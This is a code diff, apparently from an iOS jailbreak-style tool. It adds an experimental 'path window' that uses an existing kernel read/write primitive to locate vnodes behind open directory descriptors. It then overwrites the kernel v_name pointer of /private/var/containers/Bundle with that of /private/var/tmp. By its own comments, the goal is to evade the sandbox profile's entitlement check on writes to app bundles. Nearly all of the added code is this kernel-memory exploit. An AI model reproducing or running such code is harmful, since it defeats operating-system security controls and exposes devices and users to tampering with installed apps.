@@ -383,6 +383,7 @@ NSDictionary<NSString *, NSString *> *krw_sandbox_issue_tokens(
 #pragma mark - File ownership
 
 #import <sys/mount.h>
+#import <sys/param.h>
 #import <sys/stat.h>
 
 // XNU layout used to reach a file's APFS inode from one of our descriptors.
@@ -578,4 +579,145 @@ NSArray<NSString *> *krw_apfs_take_ownership(NSArray<NSString *> *paths,
         ElapsedMilliseconds(start));
     if (failure) *failure = walk->failure;
     return changed;
+}
+
+#pragma mark - Path window (experimental)
+
+static const uint64_t kVnodeNameOffset = 0xb8;     // v_name
+
+// Raw v_name of the directory behind `fd`, checked against `expected`.
+static BOOL VnodeNameSlot(SandboxWalk *walk, uint64_t proc, int fd,
+                          const char *expected, uint64_t *slotOut,
+                          uint64_t *rawOut) {
+    uint64_t vnode = 0, raw = 0, text[2] = {0, 0};
+    const size_t length = strlen(expected);
+    if (length < 1 || length > 15) return NO;
+    if (!VnodeForDescriptor(walk, proc, fd, &vnode) ||
+        !Read(walk, vnode + kVnodeNameOffset, &raw, sizeof raw, "v_name")) {
+        return NO;
+    }
+    if (!IsKernelPointer(Strip(raw)) ||
+        !Read(walk, Strip(raw), text, sizeof text, "name text")) return NO;
+    if (memcmp(text, expected, length + 1) != 0) {
+        return Fail(walk, @"window: vnode+%#llx is not the name \"%s\"",
+                    kVnodeNameOffset, expected);
+    }
+    *slotOut = vnode + kVnodeNameOffset;
+    *rawOut = raw;
+    return YES;
+}
+
+// The platform sandbox profile denies writes below /private/var/containers/
+// Bundle to anything without the AppBundles storage entitlement; the check is
+// made on the path the kernel builds from each vnode's cached name. While the
+// window is open the name pointer of that directory's vnode is the one of
+// /private/var/tmp, so paths below it read /private/var/containers/tmp/...
+// and no longer match. Lookups still go by the real name.
+//
+// Only the pointer inside the vnode is written: the store also reads four
+// bytes 0x40 past its target, which must stay inside the same tagged
+// allocation (a vnode is 0x100 bytes; a name string is not). Both directories
+// stay open for the life of the process, which pins the two vnodes.
+static NSString *const kWindowDirectory = @"/private/var/containers/Bundle";
+static NSString *const kWindowStandIn = @"/private/var/tmp";
+static int gWindowFD = -1, gWindowStandInFD = -1;
+static uint64_t gWindowSlot, gWindowOriginal, gWindowReplacement;
+
+BOOL krw_bundle_window_is_open(void) {
+    int fd = gWindowFD >= 0 ? gWindowFD :
+        open(kWindowDirectory.fileSystemRepresentation, O_RDONLY | O_DIRECTORY);
+    if (fd < 0) return NO;
+    char seen[MAXPATHLEN] = "";
+    const BOOL known = fcntl(fd, F_GETPATH, seen) == 0;
+    if (fd != gWindowFD) close(fd);
+    return known && strcmp(seen, kWindowDirectory.fileSystemRepresentation) != 0;
+}
+
+int krw_bundle_window(BOOL open_, uint64_t savedOriginal,
+                      void (^willOpen)(uint64_t original),
+                      krw_log_block_t logger, NSString **failure) {
+    SandboxWalk state = {.logger = logger};
+    SandboxWalk *walk = &state;
+    int result = -1;
+    KRWProcessLayout layout = {0};
+    KRWInfo info = krw_info();
+    if (!krw_is_ready() || !krw_process_layout(&layout)) {
+        Fail(walk, @"kernel read/write or the process layout is unavailable");
+        if (failure) *failure = walk->failure;
+        return -1;
+    }
+    if (gWindowFD < 0) {
+        gWindowFD = open(kWindowDirectory.fileSystemRepresentation,
+                         O_RDONLY | O_DIRECTORY);
+    }
+    if (gWindowStandInFD < 0) {
+        gWindowStandInFD = open(kWindowStandIn.fileSystemRepresentation,
+                                O_RDONLY | O_DIRECTORY);
+    }
+    if (gWindowFD < 0 || gWindowStandInFD < 0) {
+        Fail(walk, @"window: cannot open %@ or %@ (errno %d)",
+             kWindowDirectory, kWindowStandIn, errno);
+        if (failure) *failure = walk->failure;
+        return -1;
+    }
+    BOOL openedSession = info.bulkReadWindowSize != 0 &&
+        krw_kread_bulk_session_begin() == KRWStatusOK;
+    do {
+        if (!gWindowSlot) {
+            uint64_t proc = 0, vnode = 0, raw = 0, unused = 0, stand = 0;
+            uint64_t text[2] = {0, 0};
+            const char *name =
+                kWindowDirectory.lastPathComponent.fileSystemRepresentation;
+            if (!FindSelfProc(walk, &layout, info.kernelSlide, &proc) ||
+                !VnodeNameSlot(walk, proc, gWindowStandInFD,
+                    kWindowStandIn.lastPathComponent.fileSystemRepresentation,
+                    &unused, &stand) ||
+                !VnodeForDescriptor(walk, proc, gWindowFD, &vnode) ||
+                !Read(walk, vnode + kVnodeNameOffset, &raw, sizeof raw,
+                      "v_name")) {
+                if (!walk->failure) Fail(walk, @"window: names not located");
+                break;
+            }
+            // Left open by an earlier run of the app: the name it replaced
+            // was recorded before the write.
+            if (raw == stand && savedOriginal) raw = savedOriginal;
+            if (!IsKernelPointer(Strip(raw)) ||
+                !Read(walk, Strip(raw), text, sizeof text, "name text")) {
+                if (!walk->failure) Fail(walk, @"window: bad name pointer");
+                break;
+            }
+            if (memcmp(text, name, strlen(name) + 1) != 0) {
+                Fail(walk, @"window: vnode+%#llx is not the name \"%s\"",
+                     kVnodeNameOffset, name);
+                break;
+            }
+            gWindowSlot = vnode + kVnodeNameOffset;
+            gWindowOriginal = raw;
+            gWindowReplacement = stand;
+            Log(walk, @"window: slot %#llx name %#llx stand-in %#llx",
+                gWindowSlot, gWindowOriginal, gWindowReplacement);
+        }
+        const uint64_t value = open_ ? gWindowReplacement : gWindowOriginal;
+        if (open_ && willOpen) willOpen(gWindowOriginal);
+        int written = -1;
+        for (int attempt = 0; attempt < 3 && written != KRWStatusOK; ++attempt) {
+            written = krw_kwritebuf(gWindowSlot, &value, sizeof value);
+        }
+        uint64_t now = 0;
+        const BOOL readBack = Read(walk, gWindowSlot, &now, sizeof now,
+                                   "name slot");
+        if (written != KRWStatusOK || !readBack || now != value) {
+            // Never leave the slot empty or half-way: put the real name back.
+            krw_kwritebuf(gWindowSlot, &gWindowOriginal,
+                          sizeof gWindowOriginal);
+            Fail(walk, @"window: %s failed (%d, slot %#llx): %@",
+                 open_ ? "open" : "CLOSE", written, now, krw_last_error());
+            break;
+        }
+        Log(walk, @"window: %s", open_ ? "open" : "closed");
+        result = 1;
+    } while (0);
+    if (openedSession) krw_kread_bulk_session_end();
+    if (failure) *failure = walk->failure;
+    return result;
 }
